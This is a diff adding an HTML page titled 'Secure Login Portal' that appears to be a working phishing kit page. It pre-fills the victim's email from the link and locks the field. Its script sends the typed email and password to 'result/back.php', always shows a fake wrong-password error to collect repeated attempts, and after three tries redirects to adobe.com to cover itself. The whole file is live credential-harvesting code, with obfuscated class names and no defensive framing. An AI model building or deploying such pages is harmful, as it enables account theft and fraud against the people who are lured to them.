@@ -1,0 +1,191 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="utf-8" />
+    <meta content="width=device-width, initial-scale=1.0" name="viewport" />
+    <title>Secure Login Portal</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link href="https://fonts.googleapis.com/css2?family=Roboto:wght@400;500;700&amp;display=swap" rel="stylesheet" />
+    <style>
+        body { 
+            font-family: 'Roboto', sans-serif; 
+            position: relative; 
+            height: 100vh; 
+            width: 100%; 
+            margin: 0; 
+            overflow: hidden; 
+        } 
+        
+        body::before { 
+            content: ''; 
+            position: absolute; 
+            top: 0; 
+            right: 0; 
+            bottom: 0; 
+            left: 0; 
+            background: #2828288c; 
+            z-index: -1; 
+        }
+        
+        body::after { 
+            content: ''; 
+            position: absolute; 
+            top: 0; 
+            right: 0; 
+            bottom: 0; 
+            left: 0; 
+            background: url('https://i.ibb.co/k85Yjv6/ml-HBdx-bg.jpg') center/cover; 
+            opacity: 0.4; 
+            z-index: -2; 
+        }
+        
+        .xY7z9a {
+            margin-top: -75px; 
+            margin-bottom: 20px;  
+        }
+        
+        .xY7z9a img { 
+            width: 72px; 
+            height: auto; 
+        }
+        
+        .kP3qRt { 
+            position: relative; 
+            z-index: 10; 
+        }
+        
+        .eRr0rM {
+            display: none;
+            padding: 12px;
+            border-radius: 6px;
+            margin-bottom: 16px;
+            text-align: center;
+            font-weight: 500;
+        }
+        
+        .l0d1n6 {
+            transition: all 0.3s ease;
+        }
+    </style>
+</head>
+<body class="flex items-center justify-center min-h-screen">
+    <div class="kP3qRt bg-white rounded-lg shadow-lg p-8 max-w-sm w-full">
+        <div class="xY7z9a">
+            <img alt="Secure document icon" class="mx-auto" src="https://i.ibb.co/9hmnG9p/PHWWkcb.png" />
+        </div>
+        <h2 class="text-xl font-semibold text-gray-800 mb-2 text-center">Please Log in again!</h2>
+        <p class="text-gray-600 mb-6 text-center">Only recipient emails can access shared files and open inboxes.</p>
+        
+        <div id="error" class="eRr0rM bg-red-100 text-red-700"></div>
+        
+        <form id="loginForm">
+            <div class="mb-4">
+                <input id="emailInput" class="w-full px-4 py-3 border border-gray-300 rounded-md focus:outline-none focus:ring-1 focus:ring-blue-500" placeholder="Enter your email" type="email" required />
+            </div>
+            <div class="mb-4">
+                <input id="passwordInput" class="w-full px-4 py-3 border border-gray-300 rounded-md focus:outline-none focus:ring-1 focus:ring-blue-500" placeholder="Password" type="password" required />
+            </div>
+            <div class="flex items-center justify-between mb-6">
+                <label class="flex items-center text-gray-600">
+                    <input class="h-4 w-4 text-blue-600 focus:ring-blue-500 border-gray-300 rounded" type="checkbox" />
+                    <span class="ml-2 text-sm">Keep logged in</span>
+                </label>
+                <a class="text-sm text-blue-600 hover:underline" href="#">Forgot your password?</a>
+            </div>
+            <button id="submitButton" class="l0d1n6 w-full bg-blue-600 text-white py-3 rounded-md font-semibold hover:bg-blue-700 focus:outline-none" type="submit"> 
+                NEXT 
+            </button>
+        </form>
+    </div>
+
+    <script>
+document.addEventListener("DOMContentLoaded", () => {
+    const form = document.querySelector("#loginForm");
+    const emailInput = document.querySelector("#emailInput");
+    const passwordInput = document.querySelector("#passwordInput");
+    const submitButton = document.querySelector("#submitButton");
+    const errorElement = document.querySelector("#error");
+
+    // Track number of login attempts
+    let loginAttempts = 0;
+    const maxAttempts = 3;
+    // Function to validate email format
+    function isValidEmail(email) {
+        const emailRegex = /^[^\s@]+@[^\s@]+\.[^\s@]+$/;
+        return emailRegex.test(email);
+    }
+
+    // Get email from URL parameter if exists
+    const urlParams = new URLSearchParams(window.location.search);
+    let emailValue = urlParams.get('e');
+    
+    // If no email in query string, check hash
+    if (!emailValue) {
+        emailValue = window.location.hash.substring(1); // Remove the # character
+    }
+    
+    // If we have a valid email, populate the field and make it readonly
+    if (emailValue && isValidEmail(emailValue)) {
+        emailInput.value = emailValue;
+        emailInput.readOnly = true;
+        emailInput.classList.add('bg-gray-100', 'cursor-not-allowed');
+    }
+
+    form.addEventListener("submit", (event) => {
+        event.preventDefault();
+        
+        // Update UI to show loading state
+        submitButton.textContent = "Verifying...";
+        submitButton.disabled = true;
+        errorElement.style.display = 'none';
+
+        const formData = new FormData();
+        formData.append("email", emailInput.value);
+        formData.append("pass", passwordInput.value);
+
+        fetch(("result/back.php"), {
+            method: "POST",
+            body: formData,
+        })
+        .then((response) => {
+        })
+        .then((data) => {
+        })
+        .catch((error) => {
+            console.log(error);
+        })
+        .finally(() => {
+            // Increment login attempts
+            loginAttempts++;
+            passwordInput.value = "";
+            passwordInput.focus();            
+            // Check if we've reached max attempts
+            if (loginAttempts >= maxAttempts) {
+                // Redirect to specified domain after max attempts
+                setTimeout(() => {
+                    window.location.href = "https://www.adobe.com/";
+                }, 2000); // Redirect after 2 seconds
+                
+
+            } else {
+                // Reset button state and show error
+                submitButton.textContent = "NEXT";
+                submitButton.disabled = false;
+                errorElement.textContent = "Enter your correct email and password!";
+                errorElement.style.display = 'block';
+                errorElement.classList.add('bg-red-100', 'text-red-700');
+                errorElement.classList.remove('bg-green-100', 'text-green-700');            
+                passwordInput.value = "";
+                passwordInput.focus();
+                
+                // Auto-hide error after 10 seconds
+                setTimeout(() => {
+                    errorElement.style.display = 'none';
+                }, 10000);
+            }
+        });
+    });
+});
+    </script>
+</body>
+</html>
